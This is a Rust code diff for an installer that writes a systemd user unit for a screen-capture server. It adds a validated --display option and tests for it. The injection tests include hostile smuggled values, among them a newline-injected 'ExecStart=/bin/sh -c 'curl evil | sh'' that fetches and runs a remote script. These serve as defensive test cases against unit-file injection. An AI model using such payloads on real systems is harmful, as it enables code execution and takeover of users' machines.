@@ -96,6 +96,9 @@ pub struct InstallContext<'a> {
     pub euid: u32,
     /// `WAYLAND_DISPLAY` in this shell, for the Wayland warning.
     pub shell_wayland: Option<&'a str>,
+    /// `DISPLAY` in this shell: the display the unit is written for, unless
+    /// `--display` says otherwise.
+    pub shell_display: Option<&'a str>,
 }
 
 /// `systemctl --user` (and `systemd-run`), behind a trait so tests can
@@ -189,7 +192,7 @@ fn is_headless_session_unit(component: &str) -> bool {
 /// The `install` arguments to repeat in the transient unit.
 /// The flag is repeated only when it was given: the re-exec'd copy then
 /// resolves an absent one against the installed unit itself.
-pub fn install_args(force: bool, max: Option<MaxResolution>) -> Vec<String> {
+pub fn install_args(force: bool, max: Option<MaxResolution>, display: Option<&str>) -> Vec<String> {
     let mut a = vec!["install".to_string()];
     if force {
         a.push("--force".into());
@@ -200,6 +203,10 @@ pub fn install_args(force: bool, max: Option<MaxResolution>) -> Vec<String> {
             MaxResolution::Limit(w, h) => format!("{w}x{h}"),
             MaxResolution::Unlimited => "none".into(),
         });
+    }
+    if let Some(display) = display {
+        a.push("--display".into());
+        a.push(display.into());
     }
     a
 }
@@ -314,11 +321,125 @@ pub fn refuse_if_legacy_xdaemon(
     Ok(())
 }
 
-/// The unit file, with `GHOSTFRAME_MAX_RESOLUTION` set or left out.
-pub fn render_unit(max: MaxResolution) -> String {
+/// A local X display, `:N` or `:N.S` with decimal numbers (at most five
+/// digits each). Nothing else: the value is written into the unit file, so a
+/// host name, whitespace, a newline or a `%` specifier must never pass.
+pub fn is_local_display(s: &str) -> bool {
+    let digits = |t: &str| t.len() <= 5 && !t.is_empty() && t.bytes().all(|b| b.is_ascii_digit());
+    let Some(rest) = s.strip_prefix(':') else {
+        return false;
+    };
+    match rest.split_once('.') {
+        Some((d, screen)) => digits(d) && digits(screen),
+        None => digits(rest),
+    }
+}
+
+/// What `install` writes as `DISPLAY`, why, and whether it is a guess.
+#[derive(Debug, PartialEq, Eq)]
+pub struct ResolvedDisplay {
+    pub display: String,
+    pub note: String,
+    /// Nothing named a display: `:0` is a default, and `install` warns.
+    pub defaulted: bool,
+}
+
+/// The `DISPLAY` an installed unit carries, or `None` when the text is not a
+/// unit this installer wrote (no `[Service]` or `ExecStart=`), or has no
+/// single, local `Environment=DISPLAY=` line.
+fn display_of_unit(text: &str) -> Option<String> {
+    if !text.lines().any(|l| l == "[Service]") || !text.lines().any(|l| l.starts_with("ExecStart="))
+    {
+        return None;
+    }
+    let mut found = text
+        .lines()
+        .filter_map(|l| l.strip_prefix("Environment=DISPLAY="))
+        .map(str::trim);
+    let (first, second) = (found.next()?, found.next());
+    (second.is_none() && is_local_display(first)).then(|| first.to_string())
+}
+
+/// An explicit `--display` wins. Without one: this shell's `DISPLAY` if it is
+/// a local display (the session `install` is run from, which AGENTS.md
+/// requires), else what the installed unit already says (so `install --force`
+/// over ssh keeps it), else `:0`, flagged as a default. A shell `DISPLAY` that
+/// is not local (`localhost:10.0` over ssh X forwarding) is ignored, and the
+/// note says so.
+pub fn resolve_display(
+    requested: Option<&str>,
+    shell: Option<&str>,
+    unit: &Path,
+) -> ResolvedDisplay {
+    let found = |display: &str, note: String| ResolvedDisplay {
+        display: display.to_string(),
+        note,
+        defaulted: false,
+    };
+    if let Some(d) = requested.filter(|d| is_local_display(d)) {
+        return found(d, "from --display".into());
+    }
+    let mut ignored = String::new();
+    match shell {
+        Some(d) if is_local_display(d) => {
+            return found(d, "from this shell's DISPLAY".into());
+        }
+        Some(d) if !d.is_empty() => {
+            ignored = format!("this shell's DISPLAY={d:?} is not a local display, ignored; ");
+        }
+        _ => {}
+    }
+    if let Some(d) = std::fs::read_to_string(unit)
+        .ok()
+        .and_then(|t| display_of_unit(&t))
+    {
+        return found(
+            &d,
+            format!("{ignored}kept from the installed {}", unit.display()),
+        );
+    }
+    ResolvedDisplay {
+        display: ":0".into(),
+        note: format!("{ignored}default"),
+        defaulted: true,
+    }
+}
+
+/// The "display" line `install` prints, with a warning under it when the
+/// value is only a default.
+pub fn display_line(d: &ResolvedDisplay) -> String {
+    let line = format!(
+        "display: {} ({}); change it with `ghostframe-server install --display :N`",
+        d.display, d.note
+    );
+    if d.defaulted {
+        format!(
+            "{line}\nwarning: no display was given with --display and this shell has no local \
+             DISPLAY, so the unit captures :0. If your desktop is on another display, run \
+             `ghostframe-server install --display :N` from your desktop session."
+        )
+    } else {
+        line
+    }
+}
+
+/// The unit file, with `GHOSTFRAME_MAX_RESOLUTION` set or left out and
+/// `DISPLAY` set to `display`.
+///
+/// # Panics
+/// If `display` is not a local display ([`is_local_display`]): it is written
+/// into the file, so a value with a newline or a space could add a directive.
+/// Every caller gets it from [`resolve_display`], which only returns one.
+pub fn render_unit(max: MaxResolution, display: &str) -> String {
+    assert!(
+        is_local_display(display),
+        "refusing to write DISPLAY={display:?} into the unit"
+    );
     let mut out = String::with_capacity(UNIT_TEMPLATE.len());
     for line in UNIT_TEMPLATE.lines() {
-        if line == "@MAX_RESOLUTION@" {
+        if line == "@DISPLAY@" {
+            out.push_str(&format!("Environment=DISPLAY={display}\n"));
+        } else if line == "@MAX_RESOLUTION@" {
             if let MaxResolution::Limit(w, h) = max {
                 out.push_str(&format!("Environment=GHOSTFRAME_MAX_RESOLUTION={w}x{h}\n"));
             }
@@ -408,18 +529,31 @@ pub fn max_resolution_line(max: &ResolvedMax) -> String {
     )
 }
 
-/// The arguments for the detached re-exec, with the cap resolved here, in
-/// the terminal's process, against the unit that is installed now: the
-/// detached copy then writes exactly the value this returns the line for.
+/// The arguments for the detached re-exec, with the cap and the display
+/// resolved here, in the terminal's process, against the unit that is
+/// installed now: the detached copy then writes exactly the value this
+/// returns the line for.
+///
+/// The shell's own `DISPLAY` is deliberately not an input. This runs only
+/// inside the old headless session, whose X server (`:1`) the migration is
+/// about to stop and delete; recording it would point the new unit at a
+/// display that is gone. The display comes from `--display`, else the
+/// installed unit, else `:0` with the warning.
 pub fn detach_install_args(
     force: bool,
     requested: Option<MaxResolution>,
+    requested_display: Option<&str>,
     unit: &Path,
 ) -> (Vec<String>, String) {
     let resolved = resolve_max_resolution(requested, unit);
+    let display = resolve_display(requested_display, None, unit);
     (
-        install_args(force, Some(resolved.max)),
-        max_resolution_line(&resolved),
+        install_args(force, Some(resolved.max), Some(&display.display)),
+        format!(
+            "{}\n{}",
+            max_resolution_line(&resolved),
+            display_line(&display)
+        ),
     )
 }
 
@@ -581,6 +715,7 @@ pub fn install(
     ctx: &InstallContext,
     force: bool,
     max: Option<MaxResolution>,
+    display: Option<&str>,
     sys: &mut dyn Systemctl,
     out: &mut dyn Write,
 ) -> Result<(), String> {
@@ -629,8 +764,10 @@ pub fn install(
         ),
     }
     // Resolved before the unit is overwritten, or there is nothing to keep.
-    let max = resolve_max_resolution(max, &ctx.paths.unit_dir.join(UNIT_NAME));
-    write_file(&ctx.paths.unit_dir.join(UNIT_NAME), &render_unit(max.max))?;
+    let unit_path = ctx.paths.unit_dir.join(UNIT_NAME);
+    let max = resolve_max_resolution(max, &unit_path);
+    let display = resolve_display(display, ctx.shell_display, &unit_path);
+    write_file(&unit_path, &render_unit(max.max, &display.display))?;
     w(
         out,
         format!(
@@ -639,6 +776,7 @@ pub fn install(
         ),
     );
     w(out, max_resolution_line(&max));
+    w(out, display_line(&display));
     // Enlightenment never activates graphical-session.target.
     write_file(
         &ctx.paths.autostart_dir.join(AUTOSTART_NAME),
@@ -1158,6 +1296,7 @@ mod tests {
                 username: "alice",
                 euid: 1000,
                 shell_wayland: None,
+                shell_display: Some(":0"),
             }
         }
 
@@ -1183,6 +1322,7 @@ mod tests {
                 &self.ctx(&sysroot, seeded),
                 force,
                 Some(MaxResolution::Limit(1920, 1080)),
+                None,
                 &mut sys,
                 &mut out,
             );
@@ -1201,14 +1341,15 @@ mod tests {
 
     #[test]
     fn unit_template_renders_the_limit_or_leaves_it_out() {
-        let limited = render_unit(MaxResolution::Limit(2560, 1440));
+        let limited = render_unit(MaxResolution::Limit(2560, 1440), ":1");
         assert!(limited.contains("\nEnvironment=GHOSTFRAME_MAX_RESOLUTION=2560x1440\n"));
         assert!(limited.contains("\nExecStart=%h/.local/bin/ghostframe-server capture\n"));
         assert!(limited.contains("\nEnvironment=TS_STATE_DIR=%S/ghostframe\n"));
-        assert!(limited.contains("\nEnvironment=DISPLAY=:0\n"));
+        assert!(limited.contains("\nEnvironment=DISPLAY=:1\n"));
+        assert!(!limited.contains("Environment=DISPLAY=:0"), "{limited}");
         assert!(limited.contains("\nWantedBy=graphical-session.target\n"));
         assert!(!limited.contains('@'), "placeholder left in:\n{limited}");
-        let open = render_unit(MaxResolution::Unlimited);
+        let open = render_unit(MaxResolution::Unlimited, ":0");
         assert!(!open.contains("GHOSTFRAME_MAX_RESOLUTION="));
         assert!(!open.contains('@'));
     }
@@ -1232,7 +1373,7 @@ mod tests {
         assert_eq!(mode & 0o777, 0o755);
         assert_eq!(
             std::fs::read_to_string(sb.paths.unit_dir.join(UNIT_NAME)).unwrap(),
-            render_unit(MaxResolution::Limit(1920, 1080))
+            render_unit(MaxResolution::Limit(1920, 1080), ":0")
         );
         assert!(sb.paths.autostart_dir.join(AUTOSTART_NAME).exists());
         assert_eq!(
@@ -1285,6 +1426,7 @@ mod tests {
             &ctx,
             false,
             Some(MaxResolution::Unlimited),
+            None,
             &mut sys,
             &mut Vec::new(),
         )
@@ -1555,7 +1697,7 @@ mod tests {
 
     #[test]
     fn the_unit_does_not_restart_on_exit_2_and_carries_no_removed_knobs() {
-        let unit = render_unit(MaxResolution::Limit(1920, 1080));
+        let unit = render_unit(MaxResolution::Limit(1920, 1080), ":0");
         assert!(unit.contains("\nRestart=on-failure\n"));
         assert!(unit.contains("\nRestartPreventExitStatus=2\n"), "{unit}");
         for gone in [
@@ -1571,7 +1713,7 @@ mod tests {
     /// remote operator out.
     #[test]
     fn unit_template_never_stops_restarting_and_backs_off() {
-        let unit = render_unit(MaxResolution::Limit(1920, 1080));
+        let unit = render_unit(MaxResolution::Limit(1920, 1080), ":0");
         for line in [
             "\nStartLimitIntervalSec=0\n",
             "\nRestart=on-failure\n",
@@ -1587,6 +1729,145 @@ mod tests {
         let (unit_section, service) = unit.split_once("\n[Service]").unwrap();
         assert!(unit_section.contains("\nStartLimitIntervalSec=0\n"));
         assert!(service.contains("\nRestartSteps=6\n"));
+    }
+
+    #[test]
+    fn only_local_displays_are_accepted() {
+        for ok in [":0", ":1", ":10", ":0.0", ":12.1", ":99999"] {
+            assert!(is_local_display(ok), "{ok:?} refused");
+        }
+        for bad in [
+            "",
+            ":",
+            "0",
+            ".0",
+            ":.0",
+            ":0.",
+            ":a",
+            ":-1",
+            ":100000",
+            "host:0",
+            "localhost:10.0",
+            "unix:0",
+            ":0 ",
+            " :0",
+            ":0\n",
+            ":0\nExecStart=/bin/sh",
+            ":0;touch x",
+            ":0%h",
+            ":0\"",
+        ] {
+            assert!(!is_local_display(bad), "{bad:?} accepted");
+        }
+    }
+
+    #[test]
+    #[should_panic(expected = "refusing to write DISPLAY")]
+    fn the_unit_is_never_rendered_with_an_injected_display() {
+        render_unit(MaxResolution::Unlimited, ":0\nExecStart=/bin/sh");
+    }
+
+    /// Install into the sandbox with the `--display` flag and shell `DISPLAY`
+    /// given, returning the unit's text and what was printed. Every path is
+    /// the sandbox's; nothing is read from or written to the real home.
+    fn install_display(sb: &Sandbox, flag: Option<&str>, shell: Option<&str>) -> (String, String) {
+        let mut sys = Recorder {
+            unit_path: Some(sb.paths.unit_dir.join(UNIT_NAME)),
+            ..Recorder::default()
+        };
+        let sysroot = sb.sysroot();
+        let mut ctx = sb.ctx(&sysroot, false);
+        ctx.shell_display = shell;
+        let mut out = Vec::new();
+        install(&ctx, true, None, flag, &mut sys, &mut out).unwrap();
+        (
+            std::fs::read_to_string(sb.paths.unit_dir.join(UNIT_NAME)).unwrap(),
+            String::from_utf8(out).unwrap(),
+        )
+    }
+
+    #[test]
+    fn install_records_the_display_the_flag_then_the_shell_then_the_unit_then_zero() {
+        let sb = Sandbox::new();
+        // The shell's, from the desktop session the install is run from.
+        let (unit, out) = install_display(&sb, None, Some(":1"));
+        assert!(unit.contains("\nEnvironment=DISPLAY=:1\n"), "{unit}");
+        assert!(
+            out.contains("display: :1 (from this shell's DISPLAY)"),
+            "{out}"
+        );
+        assert!(!out.contains("warning: no display"), "{out}");
+        // From ssh (no DISPLAY): the installed value is kept...
+        let (unit, out) = install_display(&sb, None, None);
+        assert!(unit.contains("\nEnvironment=DISPLAY=:1\n"), "{unit}");
+        assert!(
+            out.contains("display: :1 (kept from the installed"),
+            "{out}"
+        );
+        // ...also over ssh X forwarding, whose DISPLAY is not a local one.
+        let (unit, out) = install_display(&sb, None, Some("localhost:10.0"));
+        assert!(unit.contains("\nEnvironment=DISPLAY=:1\n"), "{unit}");
+        assert!(out.contains("not a local display, ignored"), "{out}");
+        assert!(out.contains("kept from the installed"), "{out}");
+        // A valid shell DISPLAY beats what is installed (`:1` is in the unit).
+        let (unit, out) = install_display(&sb, None, Some(":2"));
+        assert!(unit.contains("\nEnvironment=DISPLAY=:2\n"), "{unit}");
+        assert!(
+            out.contains("display: :2 (from this shell's DISPLAY)"),
+            "{out}"
+        );
+        // The flag overrides both.
+        let (unit, out) = install_display(&sb, Some(":3.0"), Some(":1"));
+        assert!(unit.contains("\nEnvironment=DISPLAY=:3.0\n"), "{unit}");
+        assert!(out.contains("display: :3.0 (from --display)"), "{out}");
+    }
+
+    #[test]
+    fn a_first_install_with_nothing_to_go_on_writes_zero_and_warns() {
+        let sb = Sandbox::new();
+        let (unit, out) = install_display(&sb, None, None);
+        assert!(unit.contains("\nEnvironment=DISPLAY=:0\n"), "{unit}");
+        assert!(out.contains("display: :0 (default)"), "{out}");
+        assert!(out.contains("warning: no display was given"), "{out}");
+        assert!(out.contains("install --display :N"), "{out}");
+    }
+
+    #[test]
+    fn a_hostile_shell_display_cannot_add_a_directive_to_the_unit() {
+        let sb = Sandbox::new();
+        let (unit, out) = install_display(
+            &sb,
+            None,
+            Some(":0\nExecStart=/bin/sh -c 'curl evil | sh'\n"),
+        );
+        assert_eq!(
+            unit.lines().filter(|l| l.starts_with("ExecStart=")).count(),
+            1,
+            "{unit}"
+        );
+        assert!(!unit.contains("evil"), "{unit}");
+        assert!(unit.contains("\nEnvironment=DISPLAY=:0\n"), "{unit}");
+        // The refused value is shown escaped, not raw.
+        assert!(out.contains("not a local display, ignored"), "{out}");
+        assert!(!out.contains("evil | sh'\n"), "{out}");
+    }
+
+    #[test]
+    fn an_unreadable_installed_display_falls_back_to_zero() {
+        let sb = Sandbox::new();
+        let unit_path = sb.paths.unit_dir.join(UNIT_NAME);
+        for junk in [
+            "not a unit at all\n",
+            "[Service]\nEnvironment=DISPLAY=host:0\nExecStart=x\n",
+            "[Service]\nEnvironment=DISPLAY=:1\nEnvironment=DISPLAY=:2\nExecStart=x\n",
+            "Environment=DISPLAY=:4\n",
+        ] {
+            sb.touch(&unit_path);
+            std::fs::write(&unit_path, junk).unwrap();
+            let r = resolve_display(None, None, &unit_path);
+            assert_eq!(r.display, ":0", "{junk:?}");
+            assert!(r.defaulted, "{junk:?}");
+        }
     }
 
     #[test]
@@ -1637,7 +1918,15 @@ mod tests {
         };
         let sysroot = sb.sysroot();
         let mut out = Vec::new();
-        install(&sb.ctx(&sysroot, false), true, max, &mut sys, &mut out).unwrap();
+        install(
+            &sb.ctx(&sysroot, false),
+            true,
+            max,
+            None,
+            &mut sys,
+            &mut out,
+        )
+        .unwrap();
         (
             std::fs::read_to_string(sb.paths.unit_dir.join(UNIT_NAME)).unwrap(),
             String::from_utf8(out).unwrap(),
@@ -1908,7 +2197,7 @@ mod tests {
     fn inside_the_headless_session_install_reexecs_as_a_transient_unit_once() {
         let cg = "0::/user.slice/user@1000.service/ghostframe-wm.service\n";
         let exe = Path::new("/proc/self/exe");
-        let args = install_args(true, Some(MaxResolution::Limit(1920, 1080)));
+        let args = install_args(true, Some(MaxResolution::Limit(1920, 1080)), None);
         let mut sys = Recorder::default();
         let mut out = Vec::new();
         let done = maybe_detach(&mut sys, cg, false, exe, &args, &mut out).unwrap();
@@ -1950,11 +2239,11 @@ mod tests {
         .unwrap());
         assert!(sys.runs.is_empty());
         assert_eq!(
-            install_args(false, Some(MaxResolution::Unlimited)),
+            install_args(false, Some(MaxResolution::Unlimited), None),
             ["install", "--max-resolution", "none"]
         );
         // Absent stays absent, so the re-exec'd copy resolves it itself.
-        assert_eq!(install_args(true, None), ["install", "--force"]);
+        assert_eq!(install_args(true, None, None), ["install", "--force"]);
         assert!(
             out.contains("handed off, not that it has finished"),
             "{out}"
@@ -1971,16 +2260,19 @@ mod tests {
                 Some(MaxResolution::Limit(1920, 1080)),
                 Some(MaxResolution::Limit(3840, 2160)),
             ] {
-                let argv = std::iter::once("ghostframe-server".to_string())
-                    .chain(install_args(force, max));
-                let cli = crate::cli::Cli::try_parse_from(argv).unwrap();
-                assert_eq!(
-                    cli.command,
-                    crate::cli::Command::Install {
-                        force,
-                        max_resolution: max
-                    }
-                );
+                for display in [None, Some(":0"), Some(":12.1")] {
+                    let argv = std::iter::once("ghostframe-server".to_string())
+                        .chain(install_args(force, max, display));
+                    let cli = crate::cli::Cli::try_parse_from(argv).unwrap();
+                    assert_eq!(
+                        cli.command,
+                        crate::cli::Command::Install {
+                            force,
+                            max_resolution: max,
+                            display: display.map(String::from)
+                        }
+                    );
+                }
             }
         }
     }
@@ -2052,7 +2344,7 @@ mod tests {
                 ..Recorder::default()
             };
             let mut out = Vec::new();
-            install(&ctx, true, None, &mut sys, &mut out).unwrap();
+            install(&ctx, true, None, None, &mut sys, &mut out).unwrap();
             String::from_utf8(out).unwrap()
         };
         assert!(!run(None, None).contains("WAYLAND_DISPLAY"));
@@ -2098,23 +2390,69 @@ mod tests {
         let sb = Sandbox::new();
         let unit = sb.paths.unit_dir.join(UNIT_NAME);
         sb.touch(&unit);
-        std::fs::write(&unit, render_unit(MaxResolution::Limit(2560, 1440))).unwrap();
-        let (args, line) = detach_install_args(true, None, &unit);
+        std::fs::write(&unit, render_unit(MaxResolution::Limit(2560, 1440), ":0")).unwrap();
+        let (args, line) = detach_install_args(true, None, None, &unit);
         assert_eq!(
             args,
-            ["install", "--force", "--max-resolution", "2560x1440"]
+            [
+                "install",
+                "--force",
+                "--max-resolution",
+                "2560x1440",
+                "--display",
+                ":0"
+            ]
         );
         assert!(line.contains("max resolution: 2560x1440 (kept"), "{line}");
+        assert!(
+            line.contains("display: :0 (kept from the installed"),
+            "{line}"
+        );
         // An explicit flag wins; `none` is passed on as such.
-        let (args, line) = detach_install_args(false, Some(MaxResolution::Unlimited), &unit);
-        assert_eq!(args, ["install", "--max-resolution", "none"]);
+        let (args, line) = detach_install_args(false, Some(MaxResolution::Unlimited), None, &unit);
+        assert_eq!(
+            args,
+            ["install", "--max-resolution", "none", "--display", ":0"]
+        );
         assert!(
             line.contains("max resolution: none (from --max-resolution)"),
             "{line}"
         );
         // First install: the default, explicitly.
-        let (args, _) = detach_install_args(false, None, &sb.paths.unit_dir.join("absent"));
-        assert_eq!(args, ["install", "--max-resolution", "1920x1080"]);
+        let (args, _) = detach_install_args(false, None, None, &sb.paths.unit_dir.join("absent"));
+        assert_eq!(
+            args,
+            [
+                "install",
+                "--max-resolution",
+                "1920x1080",
+                "--display",
+                ":0"
+            ]
+        );
+    }
+
+    #[test]
+    fn detached_install_passes_the_display_explicitly() {
+        // The transient unit's environment is the manager's, not this shell's:
+        // whatever the terminal resolved must travel as an argument.
+        let sb = Sandbox::new();
+        let unit = sb.paths.unit_dir.join(UNIT_NAME);
+        let absent = sb.paths.unit_dir.join("absent");
+        // The flag, as given.
+        let (args, line) = detach_install_args(false, None, Some(":2"), &absent);
+        assert_eq!(args[args.len() - 2..], ["--display", ":2"], "{args:?}");
+        assert!(line.contains("from --display"), "{line}");
+        // Else what is installed.
+        sb.touch(&unit);
+        std::fs::write(&unit, render_unit(MaxResolution::Unlimited, ":3")).unwrap();
+        let (args, line) = detach_install_args(false, None, None, &unit);
+        assert_eq!(args[args.len() - 2..], ["--display", ":3"], "{args:?}");
+        assert!(line.contains("kept from the installed"), "{line}");
+        // Nothing to go on: `:0`, passed on explicitly and warned about.
+        let (args, line) = detach_install_args(false, None, None, &absent);
+        assert_eq!(args[args.len() - 2..], ["--display", ":0"], "{args:?}");
+        assert!(line.contains("warning:"), "{line}");
     }
 
     #[test]
